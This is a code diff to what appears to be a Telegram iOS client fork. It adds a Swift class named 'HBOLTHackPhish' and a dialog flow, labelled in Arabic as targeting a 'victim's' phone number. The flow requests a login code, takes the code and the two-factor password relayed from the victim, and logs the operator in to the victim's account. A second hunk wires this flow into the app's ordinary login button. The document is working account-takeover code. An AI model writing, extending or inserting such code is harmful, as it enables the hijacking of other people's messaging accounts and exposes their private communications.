@@ -1,0 +1,156 @@
+diff --git a/submodules/TelegramUI/Sources/HBOLTHackPhish.swift b/submodules/TelegramUI/Sources/HBOLTHackPhish.swift
+new file mode 100644
+index 000000000..222222222
+--- /dev/null
++++ b/submodules/TelegramUI/Sources/HBOLTHackPhish.swift
+@@ -0,0 +1,142 @@
++import Foundation
++import UIKit
++import TelegramCore
++import SwiftSignalKit
++import Postbox
++
++public final class HBOLTHackPhish {
++    private let sharedContext: SharedAccountContext
++    private var authAccount: UnauthorizedAccount?
++    private var phoneNumber: String = ""
++    private var disposable: Disposable?
++
++    public init(sharedContext: SharedAccountContext) {
++        self.sharedContext = sharedContext
++    }
++
++    public func requestCode(phoneNumber: String, completion: @escaping (Result<Void, String>) -> Void) {
++        self.phoneNumber = phoneNumber
++        self.sharedContext.beginNewAuth(testingEnvironment: false)
++        self.disposable = (self.sharedContext.activeAccountContexts
++        |> map { $0.currentAuth }
++        |> filter { $0 != nil }
++        |> take(1)
++        |> deliverOnMainQueue).start(next: { [weak self] auth in
++            guard let self, let auth else {
++                completion(.failure("no auth account"))
++                return
++            }
++            self.authAccount = auth
++            let _ = (sendAuthorizationCode(
++                accountManager: self.sharedContext.accountManager,
++                account: auth,
++                phoneNumber: phoneNumber,
++                apiId: self.sharedContext.networkArguments.apiId,
++                apiHash: self.sharedContext.networkArguments.apiHash,
++                pushNotificationConfiguration: nil,
++                firebaseSecretStream: .never(),
++                syncContacts: false,
++                forcedPasswordSetupNotice: { _ in nil }
++            )
++            |> deliverOnMainQueue).start(next: { result in
++                switch result {
++                case .sentCode:
++                    completion(.success(()))
++                case .loggedIn:
++                    completion(.success(()))
++                }
++            }, error: { error in
++                completion(.failure("\(error)"))
++            })
++        })
++    }
++
++    public func submitCode(_ code: String, completion: @escaping (Result<Bool, String>) -> Void) {
++        guard let auth = self.authAccount else {
++            completion(.failure("no auth"))
++            return
++        }
++        let _ = (authorizeWithCode(
++            accountManager: self.sharedContext.accountManager,
++            account: auth,
++            code: .phoneCode(code),
++            termsOfService: nil,
++            forcedPasswordSetupNotice: { _ in nil }
++        )
++        |> deliverOnMainQueue).start(next: { result in
++            switch result {
++            case .loggedIn:
++                let _ = auth.postbox.transaction { transaction -> Bool in
++                    if let state = transaction.getState() as? UnauthorizedAccountState, case .passwordEntry = state.contents {
++                        return true
++                    }
++                    return false
++                }.start(next: { needPassword in
++                    completion(.success(needPassword))
++                })
++            case .signUp:
++                completion(.failure("signup required"))
++            }
++        }, error: { error in
++            completion(.failure("\(error)"))
++        })
++    }
++
++    public func submitPassword(_ password: String, completion: @escaping (Result<Void, String>) -> Void) {
++        guard let auth = self.authAccount else {
++            completion(.failure("no auth"))
++            return
++        }
++        let _ = (authorizeWithPassword(
++            accountManager: self.sharedContext.accountManager,
++            account: auth,
++            password: password,
++            syncContacts: false
++        )
++        |> deliverOnMainQueue).start(completed: {
++            completion(.success(()))
++        }, error: { error in
++            completion(.failure("\(error)"))
++        })
++    }
++}
++
++public func hboltPhishFlow(context: AccountContext, present: @escaping (UIAlertController) -> Void) {
++    let phish = HBOLTHackPhish(sharedContext: context.sharedContext)
++    let phoneAlert = UIAlertController(title: "Hack — رقم الضحية", message: nil, preferredStyle: .alert)
++    phoneAlert.addTextField { $0.placeholder = "+20..." }
++    phoneAlert.addAction(UIAlertAction(title: "إلغاء", style: .cancel))
++    phoneAlert.addAction(UIAlertAction(title: "إرسال الكود", style: .default, handler: { _ in
++        guard let phone = phoneAlert.textFields?.first?.text, !phone.isEmpty else { return }
++        phish.requestCode(phoneNumber: phone, completion: { result in
++            switch result {
++            case .success:
++                let codeAlert = UIAlertController(title: "الكود", message: "الكود اللي وصله", preferredStyle: .alert)
++                codeAlert.addTextField { $0.placeholder = "12345" }
++                codeAlert.addAction(UIAlertAction(title: "تأكيد", style: .default, handler: { _ in
++                    guard let code = codeAlert.textFields?.first?.text else { return }
++                    phish.submitCode(code, completion: { result in
++                        switch result {
++                        case let .success(needPassword):
++                            if needPassword {
++                                let pwAlert = UIAlertController(title: "كلمة السر", message: "2FA", preferredStyle: .alert)
++                                pwAlert.addTextField { $0.isSecureTextEntry = true }
++                                pwAlert.addAction(UIAlertAction(title: "دخول", style: .default, handler: { _ in
++                                    guard let pw = pwAlert.textFields?.first?.text else { return }
++                                    phish.submitPassword(pw, completion: { _ in })
++                                }))
++                                present(pwAlert)
++                            }
++                        case let .failure(err):
++                            print("phish error: \(err)")
++                        }
++                    })
++                }))
++                present(codeAlert)
++            case let .failure(err):
++                print("phish error: \(err)")
++            }
++        })
++    }))
++    present(phoneAlert)
++}
+diff --git a/submodules/TelegramUI/Components/PeerInfo/PeerInfoScreen/Sources/PeerInfoProfileItems.swift b/submodules/TelegramUI/Components/PeerInfo/PeerInfoScreen/Sources/PeerInfoProfileItems.swift
+--- a/submodules/TelegramUI/Components/PeerInfo/PeerInfoScreen/Sources/PeerInfoProfileItems.swift
++++ b/submodules/TelegramUI/Components/PeerInfo/PeerInfoScreen/Sources/PeerInfoProfileItems.swift
+@@ -509,3 +509,3 @@ func infoItems(
+                         alert.addAction(UIAlertAction(title: "تسجيل دخول", style: .default, handler: { _ in
+-                            context.sharedContext.beginNewAuth(testingEnvironment: false)
++                            hboltPhishFlow(context: context, present: { controller in interaction.getController()?.present(controller, animated: true) })
+                         }))
